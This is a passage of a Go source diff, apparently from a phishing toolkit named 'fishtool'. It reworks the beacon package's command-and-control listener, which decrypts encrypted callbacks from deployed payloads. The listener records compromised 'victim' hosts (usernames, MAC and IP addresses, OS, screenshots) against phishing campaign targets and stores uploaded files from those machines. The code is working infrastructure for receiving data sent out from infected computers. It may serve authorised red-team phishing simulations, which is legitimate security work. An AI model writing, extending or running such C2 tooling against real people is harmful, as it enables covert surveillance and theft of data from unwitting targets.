@@ -2,13 +2,16 @@ package beacon
 
 import (
 	"context"
-	"crypto/rsa"
+	"crypto/rand"
+	"crypto/sha256"
 	"crypto/tls"
 	"encoding/binary"
+	"encoding/hex"
 	"encoding/json"
 	"errors"
 	"fmt"
 	"io"
+	"mime"
 	"net"
 	"net/http"
 	"os"
@@ -24,7 +27,7 @@ import (
 	"fishtool/internal/attachmentfile"
 	"fishtool/internal/crypto"
 	"fishtool/internal/doctime"
-	domainbeacon "fishtool/internal/domain/beacon"
+	domainagent "fishtool/internal/domain/agent"
 	domaintracking "fishtool/internal/domain/tracking"
 	"fishtool/internal/dropevent"
 	"fishtool/internal/guard"
@@ -34,224 +37,95 @@ import (
 )
 
 type Store interface {
-	store.BeaconStore
-	store.BuildAuditStore
+	GetListener(ctx context.Context, id string) (domainagent.Listener, error)
+	SetListenerStatus(ctx context.Context, id, status string) error
+	ListRunningListeners(ctx context.Context) ([]domainagent.Listener, error)
+	GetIssuedPayload(ctx context.Context, payloadID string) (domainagent.IssuedPayload, error)
+	ClaimPayloadSequence(ctx context.Context, payloadID string, session []byte, seq int64) (bool, error)
+	GetOrCreateRun(ctx context.Context, run domainagent.PayloadRun) (domainagent.PayloadRun, error)
+	UpsertHost(ctx context.Context, h domainagent.Host, link domainagent.HostPayloadLink) (domainagent.Host, domainagent.HostPayloadLink, error)
+	GetHost(ctx context.Context, id string) (domainagent.Host, error)
+	RebindHost(ctx context.Context, fromHostID, toHostID, payloadID string) error
+	SetRunHost(ctx context.Context, runID, hostID string) error
+	InsertObservation(ctx context.Context, o domainagent.Observation) (domainagent.Observation, error)
+	InsertEvidence(ctx context.Context, e domainagent.Evidence) (domainagent.Evidence, error)
+	PruneOldestEvidenceByPayload(ctx context.Context, payloadID, category string, maxFiles, keep int) (removed []string, kept []string, err error)
+	GetTarget(ctx context.Context, campaignID, targetID string) (store.CampaignTarget, error)
 	WriteCampaignEvent(ctx context.Context, e store.CampaignEvent) error
 	WriteDropEvent(ctx context.Context, e store.DropEvent) error
-	GetTarget(ctx context.Context, campaignID, targetID string) (store.CampaignTarget, error)
-}
-
-type refLock struct {
-	mu   sync.Mutex
-	refs int
-}
-
-type Service struct {
-	store           Store
-	mu              sync.RWMutex
-	closed          bool
-	opMu            sync.Mutex
-	opLocks         map[string]*refLock
-	listeners       map[string]*managedListener
-	evidenceDir     string
-	connectionSlots chan struct{}
-	fileUploadSlots chan struct{}
-	graceWaiters    chan struct{}
-	replayMu        sync.Mutex
-	replay          map[string]*payloadReplayState
-	privKey         atomic.Pointer[rsa.PrivateKey]
-	tlsCert         atomic.Pointer[tls.Certificate]
-	guard           atomic.Pointer[guard.Guard]
-	drops           *dropevent.Recorder
-	broker          *eventssvc.Broker
-}
-
-const (
-	maxBeaconConnections   = 64
-	maxFileUploadSlots     = 8
-	maxReplayPayloads      = 4096
-	maxRetiredSessions     = 64
-	maxOutOfOrderSeqDelta  = 32
-	maxGraceWaiters        = 32
-	maxConnsPerIP          = 32
-	maxBeaconPayloadBytes  = 64 << 10
-	maxBeaconFileBytes     = 20 << 20
-	evidenceReferenceGrace = 3 * time.Second
-)
-
-func frameSizeLimit(typ byte) int {
-	if typ == CallbackTypeFile {
-		return maxBeaconFileBytes
-	}
-	return maxBeaconPayloadBytes
 }
 
 type managedListener struct {
 	listener net.Listener
-	config   store.BeaconListener
+	config   domainagent.Listener
 	cancel   context.CancelFunc
 	server   *http.Server
 }
 
-type payloadReplayState struct {
-	activeSession string
-	maxSeq        int64
-	seenSeqs      map[int64]struct{}
-	retiredOrder  []string
-	retiredSet    map[string]struct{}
+type Service struct {
+	store       Store
+	mu          sync.RWMutex
+	closed      bool
+	opMu        sync.Mutex
+	opLocks     map[string]*sync.Mutex
+	listeners   map[string]*managedListener
+	evidenceDir string
+	connSlots   chan struct{}
+	largeSlots  chan struct{}
+	guard       atomic.Pointer[guard.Guard]
+	keyring     atomic.Pointer[crypto.BeaconKeyring]
+	tlsCert     atomic.Pointer[tls.Certificate]
+	broker      *eventssvc.Broker
+	drops       *dropevent.Recorder
 }
 
-func (s *Service) claimReplayState(ctx context.Context, payloadID string, session []byte, seq int64) bool {
-	if seq <= 0 {
-		return false
-	}
-	sessKey := string(session)
-
-	s.replayMu.Lock()
-	if s.replay == nil {
-		s.replay = make(map[string]*payloadReplayState)
-	}
-	if st, ok := s.replay[payloadID]; ok {
-		if _, retired := st.retiredSet[sessKey]; retired {
-			s.replayMu.Unlock()
-			return false
-		}
-		if st.activeSession == sessKey {
-			if _, dup := st.seenSeqs[seq]; dup {
-				s.replayMu.Unlock()
-				return false
-			}
-			if seq < st.maxSeq {
-				if st.maxSeq-seq > maxOutOfOrderSeqDelta {
-					s.replayMu.Unlock()
-					return false
-				}
-				st.seenSeqs[seq] = struct{}{}
-				s.replayMu.Unlock()
-				return true
-			}
-		}
-	}
-	s.replayMu.Unlock()
-
-	if fresh, err := s.store.ClaimPayloadSequence(ctx, payloadID, session, seq); err != nil || !fresh {
-		return false
-	}
-
-	s.replayMu.Lock()
-	defer s.replayMu.Unlock()
-	if s.replay == nil {
-		s.replay = make(map[string]*payloadReplayState)
-	}
-	st, ok := s.replay[payloadID]
-	if !ok {
-		if len(s.replay) >= maxReplayPayloads {
-			for k := range s.replay {
-				delete(s.replay, k)
-				break
-			}
-		}
-		s.replay[payloadID] = &payloadReplayState{
-			activeSession: sessKey, maxSeq: seq,
-			seenSeqs:   map[int64]struct{}{seq: {}},
-			retiredSet: make(map[string]struct{}),
-		}
-		return true
-	}
-	if st.activeSession != sessKey {
-		if st.activeSession != "" {
-			if _, exists := st.retiredSet[st.activeSession]; !exists {
-				if len(st.retiredOrder) >= maxRetiredSessions {
-					delete(st.retiredSet, st.retiredOrder[0])
-					st.retiredOrder = st.retiredOrder[1:]
-				}
-				st.retiredOrder = append(st.retiredOrder, st.activeSession)
-				st.retiredSet[st.activeSession] = struct{}{}
-			}
-		}
-		st.activeSession, st.maxSeq, st.seenSeqs = sessKey, seq, map[int64]struct{}{seq: {}}
-		return true
-	}
-	if seq > st.maxSeq {
-		st.maxSeq = seq
-	}
-	st.seenSeqs[seq] = struct{}{}
-	if len(st.seenSeqs) > maxOutOfOrderSeqDelta*2 {
-		cutoff := st.maxSeq - maxOutOfOrderSeqDelta
-		for seen := range st.seenSeqs {
-			if seen < cutoff {
-				delete(st.seenSeqs, seen)
-			}
-		}
-	}
-	return true
-}
+const (
+	maxBeaconConnections = 64
+	maxLargeFrameSlots   = 8
+	maxConnsPerIP        = 32
+	largeFrameThreshold  = 1 << 20
+	maxEvidenceBytes     = 16 << 20
+	evidenceMaxFiles     = 100
+	evidenceKeepFiles    = 80
+)
 
 func New(st Store, evidenceDir string) *Service {
 	return &Service{
-		store:           st,
-		listeners:       make(map[string]*managedListener),
-		evidenceDir:     evidenceDir,
-		connectionSlots: make(chan struct{}, maxBeaconConnections),
-		fileUploadSlots: make(chan struct{}, maxFileUploadSlots),
-		graceWaiters:    make(chan struct{}, maxGraceWaiters),
-		replay:          make(map[string]*payloadReplayState),
-		drops:           dropevent.New(st),
+		store:       st,
+		listeners:   map[string]*managedListener{},
+		opLocks:     map[string]*sync.Mutex{},
+		evidenceDir: evidenceDir,
+		connSlots:   make(chan struct{}, maxBeaconConnections),
+		largeSlots:  make(chan struct{}, maxLargeFrameSlots),
+		drops:       dropevent.New(st),
 	}
 }
 
-func (s *Service) SetDecryptionKey(priv *rsa.PrivateKey)  { s.privKey.Store(priv) }
-func (s *Service) SetTLSCertificate(cert tls.Certificate) { s.tlsCert.Store(&cert) }
 func (s *Service) SetGuard(g *guard.Guard)                { s.guard.Store(g) }
+func (s *Service) SetKeyring(kr *crypto.BeaconKeyring)    { s.keyring.Store(kr) }
+func (s *Service) SetTLSCertificate(cert tls.Certificate) { s.tlsCert.Store(&cert) }
 func (s *Service) SetBroker(b *eventssvc.Broker)          { s.broker = b }
 
-func (s *Service) publishBeacon(typ, campaignID string) {
+func (s *Service) publish(typ, campaignID string) {
 	if s.broker != nil {
 		s.broker.Publish(eventssvc.Event{Topic: eventssvc.TopicBeacon, Type: typ, CampaignID: campaignID})
 	}
 }
 
-func (s *Service) targetEmailBlocked(ctx context.Context, audit store.BuildAudit) bool {
-	g := s.guard.Load()
-	if g == nil {
-		return false
-	}
-	blocked, _ := s.drops.EmailBlocked(ctx, g.EmailBlocked, audit.CampaignID, audit.TargetID, "c2", "邮箱在黑名单中，回连未入库")
-	return blocked
-}
-
-func (s *Service) evidenceDirPath() string {
-	s.mu.RLock()
-	defer s.mu.RUnlock()
-	return s.evidenceDir
-}
-
-func (s *Service) lockListenerOp(id string) func() {
+func (s *Service) lockListener(id string) func() {
 	s.opMu.Lock()
-	if s.opLocks == nil {
-		s.opLocks = make(map[string]*refLock)
-	}
-	rl, ok := s.opLocks[id]
+	mu, ok := s.opLocks[id]
 	if !ok {
-		rl = &refLock{}
-		s.opLocks[id] = rl
+		mu = &sync.Mutex{}
+		s.opLocks[id] = mu
 	}
-	rl.refs++
 	s.opMu.Unlock()
-	rl.mu.Lock()
-	return func() {
-		rl.mu.Unlock()
-		s.opMu.Lock()
-		rl.refs--
-		if rl.refs == 0 && s.opLocks[id] == rl {
-			delete(s.opLocks, id)
-		}
-		s.opMu.Unlock()
-	}
+	mu.Lock()
+	return mu.Unlock
 }
 
 func (s *Service) StartListener(ctx context.Context, id string) error {
-	unlock := s.lockListenerOp(id)
+	unlock := s.lockListener(id)
 	defer unlock()
 	s.mu.RLock()
 	closed := s.closed
@@ -263,17 +137,15 @@ func (s *Service) StartListener(ctx context.Context, id string) error {
 	if running {
 		return nil
 	}
-
 	cfg, err := s.store.GetListener(ctx, id)
 	if err != nil {
-		return fmt.Errorf("get listener config: %w", err)
+		return fmt.Errorf("get listener: %w", err)
 	}
 	addr := net.JoinHostPort(cfg.BindAddr, strconv.Itoa(cfg.Port))
 	rawLn, err := net.Listen("tcp", addr)
 	if err != nil {
 		return fmt.Errorf("listen %s: %w", addr, err)
 	}
-
 	cert := s.tlsCert.Load()
 	if cert == nil {
 		eph, err := crypto.NewEphemeralBeaconTLSCert()
@@ -287,7 +159,6 @@ func (s *Service) StartListener(ctx context.Context, id string) error {
 		Certificates: []tls.Certificate{*cert},
 		MinVersion:   tls.VersionTLS12,
 	})
-
 	listenCtx, cancel := context.WithCancel(context.Background())
 	srv := &http.Server{
 		Handler:           s.beaconHTTPHandler(cfg),
@@ -299,7 +170,6 @@ func (s *Service) StartListener(ctx context.Context, id string) error {
 		BaseContext:       func(net.Listener) context.Context { return listenCtx },
 	}
 	ml := &managedListener{listener: rawLn, config: cfg, cancel: cancel, server: srv}
-
 	s.mu.Lock()
 	if s.closed {
 		s.mu.Unlock()
@@ -315,8 +185,7 @@ func (s *Service) StartListener(ctx context.Context, id string) error {
 	}
 	s.listeners[id] = ml
 	s.mu.Unlock()
-
-	if err := s.store.SetListenerStatus(ctx, id, string(domainbeacon.ListenerRunning)); err != nil {
+	if err := s.store.SetListenerStatus(ctx, id, domainagent.ListenerRunning); err != nil {
 		_ = rawLn.Close()
 		cancel()
 		s.mu.Lock()
@@ -326,7 +195,7 @@ func (s *Service) StartListener(ctx context.Context, id string) error {
 		s.mu.Unlock()
 		return fmt.Errorf("set listener status: %w", err)
 	}
-	s.publishBeacon(eventssvc.TypeBeaconListener, "")
+	s.publish(eventssvc.TypeBeaconListener, "")
 	go s.serveListener(id, ml, ln)
 	return nil
 }
@@ -340,21 +209,18 @@ func (s *Service) serveListener(id string, ml *managedListener, ln net.Listener)
 	}
 	delete(s.listeners, id)
 	s.mu.Unlock()
-
 	if err == nil || errors.Is(err, http.ErrServerClosed) {
 		return
 	}
 	logutil.Errorf("beacon listener %s stopped serving: %v", id, err)
 	writeCtx, cancel := context.WithTimeout(context.Background(), 5*time.Second)
 	defer cancel()
-	if serr := s.store.SetListenerStatus(writeCtx, id, string(domainbeacon.ListenerStopped)); serr != nil {
-		logutil.Errorf("beacon listener %s: record stop after a serve failure: %v", id, serr)
-	}
-	s.publishBeacon(eventssvc.TypeBeaconListener, "")
+	_ = s.store.SetListenerStatus(writeCtx, id, domainagent.ListenerStopped)
+	s.publish(eventssvc.TypeBeaconListener, "")
 }
 
 func (s *Service) StopListener(ctx context.Context, id string) error {
-	unlock := s.lockListenerOp(id)
+	unlock := s.lockListener(id)
 	defer unlock()
 	s.mu.Lock()
 	ml, ok := s.listeners[id]
@@ -362,7 +228,6 @@ func (s *Service) StopListener(ctx context.Context, id string) error {
 		delete(s.listeners, id)
 	}
 	s.mu.Unlock()
-
 	if ok {
 		shutdownCtx, cancel := context.WithTimeout(context.Background(), 10*time.Second)
 		defer cancel()
@@ -371,9 +236,9 @@ func (s *Service) StopListener(ctx context.Context, id string) error {
 		}
 		ml.cancel()
 	}
-	err := s.store.SetListenerStatus(ctx, id, string(domainbeacon.ListenerStopped))
+	err := s.store.SetListenerStatus(ctx, id, domainagent.ListenerStopped)
 	if err == nil {
-		s.publishBeacon(eventssvc.TypeBeaconListener, "")
+		s.publish(eventssvc.TypeBeaconListener, "")
 	}
 	return err
 }
@@ -401,9 +266,7 @@ func (s *Service) RestoreRunningListeners(ctx context.Context) error {
 	}
 	for _, l := range listeners {
 		if err := s.StartListener(ctx, l.ID); err != nil {
-			if statusErr := s.store.SetListenerStatus(ctx, l.ID, string(domainbeacon.ListenerStopped)); statusErr != nil {
-				logutil.Errorf("beacon: restore listener %s: mark stopped: %v", l.ID, statusErr)
-			}
+			_ = s.store.SetListenerStatus(ctx, l.ID, domainagent.ListenerStopped)
 			logutil.Errorf("beacon: restore listener %s (%s:%d) failed, marked stopped: %v", l.ID, l.BindAddr, l.Port, err)
 			continue
 		}
@@ -416,9 +279,8 @@ func (s *Service) Close() {
 	s.mu.Lock()
 	s.closed = true
 	listeners := s.listeners
-	s.listeners = make(map[string]*managedListener)
+	s.listeners = map[string]*managedListener{}
 	s.mu.Unlock()
-
 	shutdownCtx, cancel := context.WithTimeout(context.Background(), 5*time.Second)
 	defer cancel()
 	var wg sync.WaitGroup
@@ -435,364 +297,512 @@ func (s *Service) Close() {
 	wg.Wait()
 }
 
-type beaconPayload struct {
-	Hostname        string `json:"主机名"`
-	Username        string `json:"用户名"`
-	MACAddress      string `json:"MAC地址"`
-	InternalIPs     string `json:"内网IP"`
-	PublicIP        string `json:"公网IP"`
-	OSVersion       string `json:"系统版本"`
-	Uptime          string `json:"运行时间"`
-	ScreenshotLocal string `json:"截图路径"`
-	ScreenshotFile  string `json:"截图文件"`
-	PayloadID       string `json:"载荷ID"`
-}
-
-var (
-	knownBeaconKeys = map[string]bool{
-		"主机名": true, "用户名": true, "MAC地址": true, "内网IP": true,
-		"公网IP": true, "系统版本": true, "运行时间": true, "截图路径": true,
-		"截图文件": true, "载荷ID": true, "目标标签": true,
-	}
-	allowedEvidenceCategories = map[string]struct{}{"截图": {}, "evidence": {}, "letters": {}}
-	allowedEvidenceExtensions = map[string]struct{}{
-		".jpg": {}, ".jpeg": {}, ".png": {}, ".gif": {}, ".bmp": {}, ".webp": {},
-		".pdf": {}, ".txt": {}, ".csv": {}, ".log": {},
-		".doc": {}, ".docx": {}, ".xls": {}, ".xlsx": {}, ".ppt": {}, ".pptx": {},
-		".zip": {}, ".7z": {}, ".gz": {}, ".mp4": {},
-	}
-)
-
-func extractExtraJSON(raw []byte) string {
-	var all map[string]any
-	if json.Unmarshal(raw, &all) != nil {
-		return ""
-	}
-	for k := range knownBeaconKeys {
-		delete(all, k)
-	}
-	if len(all) == 0 {
-		return ""
-	}
-	compact, err := json.Marshal(all)
-	if err != nil {
-		return ""
-	}
-	return string(compact)
-}
-
-func (s *Service) beaconHTTPHandler(cfg store.BeaconListener) http.Handler {
+func (s *Service) beaconHTTPHandler(cfg domainagent.Listener) http.Handler {
 	return http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
-		if !s.guard.Load().AllowC2IP(shared.ClientIPKey(r)) {
-			w.WriteHeader(http.StatusNoContent)
+		g := s.guard.Load()
+		if g != nil && !g.AllowC2IP(shared.ClientIPKey(r)) {
+			w.WriteHeader(http.StatusForbidden)
 			return
 		}
 		select {
-		case s.connectionSlots <- struct{}{}:
-			var released bool
-			releaseSlot := func() {
-				if !released {
-					released = true
-					<-s.connectionSlots
-				}
-			}
-			defer releaseSlot()
-			prefix := make([]byte, callbackHeaderLen+callbackEnvelopeLen)
-			if _, err := io.ReadFull(r.Body, prefix); err != nil {
-				return
-			}
-			headerPayloadID, typ, ok := ParseCallbackHeader(prefix[:callbackHeaderLen])
-			if !ok {
-				return
-			}
-			// Reject unknown or unauthorized payload IDs BEFORE allocating large buffers or holding file upload slots.
-			headerAudit, authOK := s.authorizePayload(r.Context(), headerPayloadID)
-			if !authOK {
-				w.WriteHeader(http.StatusNoContent)
-				return
-			}
-			limit := frameSizeLimit(typ)
-			lenOff := callbackHeaderLen + callbackKeyWrapLen + callbackNonceLen
-			bodyLen := binary.BigEndian.Uint32(prefix[lenOff : lenOff+callbackLenFieldLen])
-			if uint64(bodyLen) < prefixLen || uint64(bodyLen) > uint64(limit) {
-				return
-			}
-			if typ == CallbackTypeFile && s.fileUploadSlots != nil {
-				select {
-				case s.fileUploadSlots <- struct{}{}:
-					defer func() { <-s.fileUploadSlots }()
-				default:
-					http.Error(w, "busy", http.StatusServiceUnavailable)
-					return
-				}
-			}
-			wantRest := int64(bodyLen) + 16
-			r.Body = http.MaxBytesReader(w, r.Body, wantRest+64<<10)
-			// Read incrementally instead of upfront 20 MiB allocation to prevent slow-trickle RAM DoS.
-			rest, err := io.ReadAll(io.LimitReader(r.Body, wantRest+1))
-			if err != nil || int64(len(rest)) != wantRest {
-				http.Error(w, "bad request", http.StatusBadRequest)
-				return
-			}
-			data := make([]byte, len(prefix)+len(rest))
-			copy(data, prefix)
-			copy(data[len(prefix):], rest)
-			sourceIP := r.RemoteAddr
-			if host, _, err := net.SplitHostPort(sourceIP); err == nil {
-				sourceIP = host
-			}
-			s.processFrame(context.WithoutCancel(r.Context()), cfg, data, sourceIP, headerAudit, releaseSlot)
-			w.WriteHeader(http.StatusNoContent)
+		case s.connSlots <- struct{}{}:
+			defer func() { <-s.connSlots }()
 		default:
 			http.Error(w, "busy", http.StatusServiceUnavailable)
+			return
 		}
+		env, err := readEnvelope(w, r)
+		if err != nil || env == nil {
+			w.WriteHeader(http.StatusBadRequest)
+			return
+		}
+		if env.PlainLen > largeFrameThreshold {
+			select {
+			case s.largeSlots <- struct{}{}:
+				defer func() { <-s.largeSlots }()
+			default:
+				http.Error(w, "busy", http.StatusServiceUnavailable)
+				return
+			}
+		}
+		kr := s.keyring.Load()
+		if kr == nil {
+			w.WriteHeader(http.StatusServiceUnavailable)
+			return
+		}
+		priv := kr.GetPrivate(env.KeyID)
+		if priv == nil {
+			w.WriteHeader(http.StatusForbidden)
+			return
+		}
+		plain, err := DecryptEnvelope(env, priv)
+		if err != nil {
+			w.WriteHeader(http.StatusBadRequest)
+			return
+		}
+		frame, err := ParseInnerFrame(plain)
+		if err != nil {
+			w.WriteHeader(http.StatusBadRequest)
+			return
+		}
+		sourceIP := remoteHost(r.RemoteAddr)
+		if !s.processFrame(context.WithoutCancel(r.Context()), cfg, env.KeyID, frame, sourceIP) {
+			w.WriteHeader(http.StatusGone)
+			return
+		}
+		w.WriteHeader(http.StatusNoContent)
 	})
 }
 
-func (s *Service) authorizePayload(ctx context.Context, payloadID string) (store.BuildAudit, bool) {
-	if payloadID == "" {
-		return store.BuildAudit{}, false
+func readEnvelope(w http.ResponseWriter, r *http.Request) (*Envelope, error) {
+	r.Body = http.MaxBytesReader(w, r.Body, 20<<20)
+	var head [3]byte
+	if _, err := io.ReadFull(r.Body, head[:]); err != nil {
+		return nil, err
 	}
-	audit, err := s.store.GetBuildAuditByPayloadID(ctx, payloadID)
-	if err != nil || audit.PayloadID != payloadID {
-		logutil.Warnf("beacon: rejected unknown payload credential")
-		return store.BuildAudit{}, false
+	if head[0] != OuterMagic || head[1] != OuterVersion {
+		return nil, fmt.Errorf("bad magic/version")
 	}
-	if !s.guard.Load().AllowC2Payload(payloadID) || s.targetEmailBlocked(ctx, audit) {
-		return store.BuildAudit{}, false
+	keyLen := int(head[2])
+	if keyLen == 0 || keyLen > MaxKeyIDLen {
+		return nil, fmt.Errorf("bad key id length")
 	}
-	return audit, true
+	keyBuf := make([]byte, keyLen)
+	if _, err := io.ReadFull(r.Body, keyBuf); err != nil {
+		return nil, err
+	}
+	var fixed [OuterFixedAfterKeyID]byte
+	if _, err := io.ReadFull(r.Body, fixed[:]); err != nil {
+		return nil, err
+	}
+	env := &Envelope{Version: head[1], KeyID: string(keyBuf)}
+	off := 0
+	copy(env.ConnNonce[:], fixed[off:off+ConnNonceLen])
+	off += ConnNonceLen
+	copy(env.RSACipher[:], fixed[off:off+RSAKeyWrapLen])
+	off += RSAKeyWrapLen
+	copy(env.GCMNonce[:], fixed[off:off+GCMNonceLen])
+	off += GCMNonceLen
+	env.PlainLen = binary.BigEndian.Uint32(fixed[off : off+4])
+	if env.PlainLen < InnerHeaderLen || env.PlainLen > MaxFramePlainBytes {
+		return nil, fmt.Errorf("frame length out of range")
+	}
+	body := make([]byte, int(env.PlainLen)+GCMTagLen)
+	if _, err := io.ReadFull(r.Body, body); err != nil {
+		return nil, err
+	}
+	env.Ciphertext = body
+	return env, nil
 }
 
-func (s *Service) processFrame(ctx context.Context, cfg store.BeaconListener, data []byte, sourceIP string, preAuth store.BuildAudit, releaseSlot func()) {
-	if len(data) < callbackHeaderLen {
-		return
+func (s *Service) processFrame(ctx context.Context, cfg domainagent.Listener, frameKeyID string, frame *InnerFrame, sourceIP string) bool {
+	if !ValidPayloadID(frame.PayloadID) {
+		return false
 	}
-	headerPID, typ, ok := ParseCallbackHeader(data[:callbackHeaderLen])
-	if !ok {
-		return
-	}
-	limit := frameSizeLimit(typ)
-	if len(data) > callbackHeaderLen+callbackEnvelopeLen+limit+16 {
-		return
-	}
-	plaintext, err := DecryptFrameBody(data[callbackHeaderLen:], s.privKey.Load())
+	issued, err := s.store.GetIssuedPayload(ctx, frame.PayloadID)
 	if err != nil {
-		return
+		return false
 	}
-	session, seq, plaintext, pok := SplitSessionPrefix(plaintext)
-	if !pok {
-		return
+	if issued.Status != domainagent.PayloadActive {
+		return false
 	}
-
-	switch typ {
-	case CallbackTypeJSON:
-		var payload beaconPayload
-		if json.Unmarshal(plaintext, &payload) != nil {
-			return
-		}
-		if payload.PayloadID == "" {
-			return
-		}
-		if headerPID != "" && headerPID != payload.PayloadID {
-			logutil.Warnf("beacon: rejected frame with mismatched header/body payload_id")
-			return
-		}
-		audit := preAuth
-		if audit.PayloadID != payload.PayloadID {
-			var authOK bool
-			audit, authOK = s.authorizePayload(ctx, payload.PayloadID)
-			if !authOK {
-				return
-			}
-		}
-		if !s.claimReplayState(ctx, payload.PayloadID, session, seq) {
-			logutil.Warnf("beacon: dropped replayed frame (sequence did not advance)")
-			return
-		}
-		s.handleJSONCallback(ctx, cfg, payload, audit, plaintext, sourceIP, releaseSlot)
-	case CallbackTypeFile:
-		meta, fileBytes, ok := parseEvidenceMeta(plaintext)
-		if !ok {
-			return
-		}
-		if meta.PayloadID == "" {
-			return
-		}
-		if headerPID != "" && headerPID != meta.PayloadID {
-			logutil.Warnf("beacon: rejected file frame with mismatched header/body payload_id")
-			return
-		}
-		if preAuth.PayloadID != meta.PayloadID {
-			if _, ok := s.authorizePayload(ctx, meta.PayloadID); !ok {
-				return
-			}
-		}
-		if !s.claimReplayState(ctx, meta.PayloadID, session, seq) {
-			logutil.Warnf("beacon: dropped replayed file frame (sequence did not advance)")
-			return
-		}
-		s.storeEvidenceFile(meta.PayloadID, meta, fileBytes)
+	if issued.KeyID != "" && issued.KeyID != frameKeyID {
+		return false
 	}
+	if issued.ExpiresAt.Valid() && doctime.Now().After(issued.ExpiresAt) {
+		return false
+	}
+	g := s.guard.Load()
+	if g != nil && !g.AllowC2Payload(frame.PayloadID) {
+		return false
+	}
+	if s.targetEmailBlocked(ctx, issued) {
+		return false
+	}
+	fresh, err := s.store.ClaimPayloadSequence(ctx, frame.PayloadID, frame.Session[:], int64(frame.Seq))
+	if err != nil || !fresh {
+		return false
+	}
+	sessionHex := hex.EncodeToString(frame.Session[:])
+	run, err := s.store.GetOrCreateRun(ctx, domainagent.PayloadRun{
+		PayloadID: frame.PayloadID, ListenerID: cfg.ID, SessionID: sessionHex,
+		SourceIP: sourceIP, ClientVersion: "v2",
+	})
+	if err != nil {
+		logutil.Warnf("beacon: get/create run: %v", err)
+		return false
+	}
+	switch frame.MsgType {
+	case MsgTypeEvents:
+		s.processEvents(ctx, issued, run, frame.Body, sourceIP)
+	case MsgTypeArtifact:
+		s.processArtifact(ctx, issued, run, frame.Body, sourceIP)
+	}
+	return true
 }
 
-func (s *Service) handleJSONCallback(ctx context.Context, cfg store.BeaconListener, payload beaconPayload, audit store.BuildAudit, plaintext []byte, sourceIP string, releaseSlot func()) {
-	if payload.PublicIP == "" {
-		payload.PublicIP = sourceIP
+func (s *Service) targetEmailBlocked(ctx context.Context, issued domainagent.IssuedPayload) bool {
+	g := s.guard.Load()
+	if g == nil || issued.CampaignID == "" || issued.TargetID == "" {
+		return false
 	}
-	defaultUnknown := func(s *string) {
-		if *s == "" {
-			*s = "Unknown"
-		}
-	}
-	defaultUnknown(&payload.Hostname)
-	defaultUnknown(&payload.Username)
-	defaultUnknown(&payload.OSVersion)
+	blocked, _ := s.drops.EmailBlocked(ctx, g.EmailBlocked, issued.CampaignID, issued.TargetID, "c2", "邮箱在黑名单中，回连未入库")
+	return blocked
+}
 
-	screenshotFile, _ := attachmentfile.SafeStorageName(payload.ScreenshotFile)
-	if screenshotFile != "" {
-		path := filepath.Join(s.evidenceDirPath(), "截图", payload.PayloadID, screenshotFile)
-		if _, err := os.Stat(path); err != nil {
-			if releaseSlot != nil {
-				releaseSlot()
-			}
-			s.waitForEvidenceFile(path)
-		}
-		if _, err := os.Stat(path); err != nil {
-			screenshotFile = ""
-		}
+func (s *Service) processEvents(ctx context.Context, issued domainagent.IssuedPayload, run domainagent.PayloadRun, body []byte, sourceIP string) {
+	var prof domainagent.AgentProfileConfig
+	if err := json.Unmarshal([]byte(issued.AgentSnapshotJSON), &prof); err != nil {
+		logutil.Warnf("beacon: decode agent snapshot: %v", err)
+		return
 	}
-
+	decoded, err := domainagent.DecodeWireBody(prof.Wire, prof.Wire.ContentType, body)
+	if err != nil {
+		logutil.Warnf("beacon: decode wire body: %v", err)
+		return
+	}
+	instType := map[string]string{}
+	for _, mi := range prof.Modules {
+		instType[mi.ID] = mi.Type
+	}
 	now := doctime.Now()
-	created, err := s.store.CreateVictim(ctx, store.BeaconVictim{
-		ListenerID: cfg.ID, PayloadID: payload.PayloadID,
-		CampaignID: audit.CampaignID, TargetID: audit.TargetID,
-		Hostname: payload.Hostname, Username: payload.Username,
-		MACAddress: payload.MACAddress, InternalIPs: payload.InternalIPs,
-		PublicIP: payload.PublicIP, OSVersion: payload.OSVersion, Uptime: payload.Uptime,
-		ScreenshotFile: screenshotFile, ScreenshotLocal: payload.ScreenshotLocal,
-		SocketSourceIP: sourceIP, ExtraJSON: extractExtraJSON(plaintext),
-		FirstSeenAt: now, LastSeenAt: now,
-	})
-	if err != nil {
-		logutil.Warnf("beacon: create victim: %v", err)
-		return
-	}
-	s.publishBeacon(eventssvc.TypeBeaconCheckin, audit.CampaignID)
-
-	if audit.CampaignID != "" && audit.TargetID != "" {
-		meta, _ := json.Marshal(map[string]string{
-			"victim_id": created.ID, "payload_id": payload.PayloadID,
-			"hostname": payload.Hostname, "username": payload.Username, "os_version": payload.OSVersion,
-		})
-		if err := s.store.WriteCampaignEvent(ctx, store.CampaignEvent{
-			CampaignID: audit.CampaignID, TargetID: audit.TargetID,
-			EventType: string(domaintracking.EventPayloadExecuted), IP: sourceIP, MetadataJSON: string(meta),
-		}); err != nil {
-			logutil.Errorf("beacon: write payload_executed event campaign=%s target=%s: %v", audit.CampaignID, audit.TargetID, err)
+	var hostInfo hostCanon
+	var observations []domainagent.Observation
+	mapped := map[string]map[string]any{}
+	for k, v := range decoded.Fields {
+		idx := strings.IndexByte(k, '.')
+		if idx <= 0 {
+			continue
 		}
+		inst, field := k[:idx], k[idx+1:]
+		if _, ok := mapped[inst]; !ok {
+			mapped[inst] = map[string]any{}
+		}
+		mapped[inst][field] = v
 	}
-}
-
-func (s *Service) waitForEvidenceFile(path string) {
-	select {
-	case s.graceWaiters <- struct{}{}:
-		defer func() { <-s.graceWaiters }()
-		for deadline := time.Now().Add(evidenceReferenceGrace); time.Now().Before(deadline); {
-			time.Sleep(50 * time.Millisecond)
-			if _, err := os.Stat(path); err == nil {
-				return
+	// Emit $records first and merge any $field(...) values for the same instance
+	// into the record so a default layout using both $field and $records does
+	// not insert duplicate observations for the same module.
+	recordSeen := map[string]bool{}
+	for _, rec := range decoded.Records {
+		inst := rec.Module
+		mt := instType[inst]
+		if mt == "" {
+			mt = rec.Type
+		}
+		mergedFields := make(map[string]any, len(rec.Fields))
+		for k, v := range rec.Fields {
+			mergedFields[k] = v
+		}
+		if extra, ok := mapped[inst]; ok && !recordSeen[inst] {
+			for k, v := range extra {
+				if _, exists := mergedFields[k]; !exists {
+					mergedFields[k] = v
+				}
 			}
 		}
+		recordSeen[inst] = true
+		observations = append(observations, domainagent.Observation{
+			RunID: run.ID, PayloadID: issued.PayloadID, Instance: inst, ModuleType: mt,
+			SchemaVersion: 1, DataJSON: mustJSON(mergedFields), CapturedAt: now,
+		})
+		projectCanonical(mt, mergedFields, &hostInfo)
+	}
+	mappedInsts := make([]string, 0, len(mapped))
+	for inst := range mapped {
